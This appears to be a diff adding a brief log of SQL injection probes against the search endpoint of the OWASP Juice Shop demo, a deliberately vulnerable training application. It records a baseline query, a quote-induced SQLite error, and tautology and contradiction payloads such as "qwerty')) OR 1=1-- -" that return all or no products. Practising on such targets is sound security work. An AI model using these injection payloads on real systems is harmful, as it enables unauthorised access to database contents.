@@ -1,0 +1,7 @@
+Independent read-only check — official OWASP Juice Shop demo search endpoint
+UTC: 2026-12-28T09:03:51Z
+Endpoint: https://demo.owasp-juice.shop/rest/products/search
+baseline q=apple                 payload='apple'                          HTTP 200 bytes= 1617 json status=success items=3
+quote error q=apple'             payload="apple'"                         HTTP 500 bytes=  994 title=Error: SQLITE_ERROR: near "'%'": syntax error
+tautology paren-comment          payload="qwerty')) OR 1=1-- -"           HTTP 200 bytes=34158 json status=success items=56
+contradiction paren-comment      payload="qwerty')) OR 1=2-- -"           HTTP 200 bytes=   30 json status=success items=0
